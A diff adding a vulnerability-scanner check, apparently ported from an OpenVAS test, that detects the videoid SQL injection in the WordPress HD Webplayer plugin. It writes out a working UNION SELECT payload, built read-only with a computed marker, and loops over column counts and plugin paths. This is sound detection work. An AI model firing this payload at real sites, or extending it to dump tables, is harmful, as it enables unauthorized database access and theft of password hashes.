@@ -1,0 +1,100 @@
+# WordPress HD Webplayer plugin playlist.php videoid SQL injection
+#
+# The videoid parameter of wp-content/plugins/(hd-)webplayer/playlist.php is placed in an SQL query without escaping, so a
+# UNION SELECT with the right number of columns shows its values in the XML playlist.
+#
+# Detection (benign real-exploitation proof, QoD 75): for each plugin folder (webplayer, hd-webplayer) under the web root and
+# /wordpress, and for every column count from 4 to 15, the feed requests
+#   playlist.php?videoid=1 /*!UNION*/ /*!SELECT*/ CONCAT(0x4e4f43544953,A*B),2,3,...,N
+# with two random numbers A and B. The reply must be a playlist document that shows NOCTIS followed by A*B, a value computed by
+# the database that appears nowhere in the request, so a page that merely echoes the query cannot match. Read-only: no table is
+# touched (there is no FROM clause).
+#
+# Ported from OpenVAS/Greenbone NVT 2012/gb_wordpress_hd_webplayer_plugin_mult_sql_inj_vuln.nasl (GPL-2.0-only).
+# Improvement over the NASL: a computed product instead of a wp_users dump (no user ID is read), and no assumption on
+# the table prefix.
+uid: 1e6dd186-fea8-4e54-9d3c-b55651f573c2
+name: "WordPress HD Webplayer plugin playlist.php videoid SQL injection"
+description: |
+  Tests the WordPress HD Webplayer plugin for the SQL injection in the videoid parameter of playlist.php.
+
+  Under the web root and /wordpress, for the webplayer and hd-webplayer plugin folders, the feed requests playlist.php with
+  a videoid that appends a UNION SELECT of four to fifteen columns, the first being a string built from two random numbers
+  multiplied by the database. The injection is confirmed when the playlist document shows that string, a value that
+  appears nowhere in the request. No table is read or written.
+cves: []
+severity: high
+category: sqli
+confidence_base: 0.30
+tags: [wordpress, hd-webplayer, php, sqli, union]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  # OpenVAS/Greenbone NASL 2012/gb_wordpress_hd_webplayer_plugin_mult_sql_inj_vuln.nasl (GPL-2.0-only)
+  - "https://www.exploit-db.com/search?q=HD+Webplayer"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      let a = rand_int(1000, 9000);
+      let b = rand_int(1000, 9000);
+      #{ a: a, b: b, sum: (a * b).to_string() }
+    store_as: g
+
+  # Loop group: every following step runs once per "<folder>|<plugin>|<columns>" item.
+  - id: init-cur
+    action: set_var
+    var_name: cur
+    var_value: {path: "", ok: false}
+    loop:
+      over: ["|webplayer|4", "|webplayer|5", "|webplayer|6", "|webplayer|7", "|webplayer|8", "|webplayer|9", "|webplayer|10", "|webplayer|11", "|webplayer|12", "|webplayer|13", "|webplayer|14", "|webplayer|15", "|hd-webplayer|4", "|hd-webplayer|5", "|hd-webplayer|6", "|hd-webplayer|7", "|hd-webplayer|8", "|hd-webplayer|9", "|hd-webplayer|10", "|hd-webplayer|11", "|hd-webplayer|12", "|hd-webplayer|13", "|hd-webplayer|14", "|hd-webplayer|15", "/wordpress|webplayer|4", "/wordpress|webplayer|5", "/wordpress|webplayer|6", "/wordpress|webplayer|7", "/wordpress|webplayer|8", "/wordpress|webplayer|9", "/wordpress|webplayer|10", "/wordpress|webplayer|11", "/wordpress|webplayer|12", "/wordpress|webplayer|13", "/wordpress|webplayer|14", "/wordpress|webplayer|15", "/wordpress|hd-webplayer|4", "/wordpress|hd-webplayer|5", "/wordpress|hd-webplayer|6", "/wordpress|hd-webplayer|7", "/wordpress|hd-webplayer|8", "/wordpress|hd-webplayer|9", "/wordpress|hd-webplayer|10", "/wordpress|hd-webplayer|11", "/wordpress|hd-webplayer|12", "/wordpress|hd-webplayer|13", "/wordpress|hd-webplayer|14", "/wordpress|hd-webplayer|15"]
+      var: item
+
+  - id: init-probe
+    action: set_var
+    var_name: probe
+    var_value: {status: 0, body: ""}
+
+  - id: build
+    action: script
+    code: |
+      let p = item.split("|");
+      let n = parse_int(p[2]);
+      let cols = "";
+      for i in 2..=n { cols += "," + i.to_string(); }
+      #{ path: p[0] + "/wp-content/plugins/" + p[1] + "/playlist.php?videoid=1+/*!UNION*/+/*!SELECT*/+CONCAT(0x4e4f43544953," + g.a.to_string() + "*" + g.b.to_string() + ")" + cols, ok: false }
+    store_as: cur
+
+  - id: probe
+    action: http_request
+    method: GET
+    path: "{{cur.path}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: probe
+
+  - id: verdict
+    action: script
+    code: |
+      let pb = if type_of(probe.body) == "string" { probe.body } else { "" };
+      #{ ok: probe.status == 200 && pb.contains("<playlist") && pb.contains("NOCTIS" + g.sum) }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "WordPress HD Webplayer plugin playlist.php videoid SQL injection"
+        description: "The videoid parameter of the HD Webplayer plugin playlist.php was placed in an SQL query without escaping: a UNION SELECT whose first column is a string computed by the database from two random numbers was returned in the playlist document. An attacker can read any table of the WordPress database, including user password hashes."
+        remediation: "Update or remove the HD Webplayer plugin; the videoid parameter must be cast to an integer and queried with prepared statements."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "{{cur.path}} returned a playlist showing NOCTIS{{g.sum}}, computed by the database from two random numbers"
+      stop: true
